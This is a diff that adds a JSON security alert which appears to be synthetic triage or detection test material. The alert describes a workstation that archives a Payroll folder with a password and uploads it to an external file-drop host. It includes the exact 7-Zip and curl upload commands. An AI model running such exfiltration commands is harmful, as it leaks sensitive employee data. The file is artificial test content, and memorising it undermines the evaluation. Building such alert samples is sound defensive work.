@@ -1,0 +1,74 @@
+{
+ "alert_id": "HOLD3-01",
+ "title": "Archive created, then a large upload from a workstation",
+ "source": "NDR",
+ "host": "WS-FIN-61",
+ "description": "An archive was created in Temp and outbound volume rose sharply.",
+ "process_events": [
+  {
+   "timestamp": "2026-11-10T14:00:00Z",
+   "pid": 2000,
+   "ppid": 640,
+   "image": "C:\\Windows\\explorer.exe",
+   "command_line": "C:\\Windows\\Explorer.EXE",
+   "user": "CORP\\hmoore"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:10Z",
+   "pid": 8100,
+   "ppid": 2000,
+   "image": "C:\\Windows\\System32\\cmd.exe",
+   "command_line": "cmd.exe",
+   "user": "CORP\\hmoore"
+  },
+  {
+   "timestamp": "2026-11-10T14:00:20Z",
+   "pid": 8110,
+   "ppid": 8100,
+   "image": "C:\\Program Files\\7-Zip\\7z.exe",
+   "command_line": "\"C:\\Program Files\\7-Zip\\7z.exe\" a -pQ4close C:\\Users\\hmoore\\AppData\\Local\\Temp\\q.7z C:\\Users\\hmoore\\Documents\\Payroll",
+   "user": "CORP\\hmoore"
+  },
+  {
+   "timestamp": "2026-11-10T14:01:35Z",
+   "pid": 8120,
+   "ppid": 8100,
+   "image": "C:\\Windows\\System32\\curl.exe",
+   "command_line": "curl.exe -T C:\\Users\\hmoore\\AppData\\Local\\Temp\\q.7z https://transfer.filedrop-share.example/upload",
+   "user": "CORP\\hmoore"
+  }
+ ],
+ "network_connections": [
+  {
+   "timestamp": "2026-11-10T14:01:37Z",
+   "pid": 8120,
+   "src_ip": "10.20.7.61",
+   "dst_ip": "203.0.113.177",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 16800000,
+   "bytes_in": 42000,
+   "domain": "transfer.filedrop-share.example"
+  },
+  {
+   "timestamp": "2026-11-10T14:02:20Z",
+   "pid": 8120,
+   "src_ip": "10.20.7.61",
+   "dst_ip": "203.0.113.177",
+   "dst_port": 443,
+   "protocol": "tcp",
+   "bytes_out": 17300000,
+   "bytes_in": 39000,
+   "domain": "transfer.filedrop-share.example"
+  }
+ ],
+ "dns_queries": [
+  {
+   "timestamp": "2026-11-10T14:01:36Z",
+   "query": "transfer.filedrop-share.example",
+   "response_ips": [
+    "203.0.113.177"
+   ]
+  }
+ ]
+}
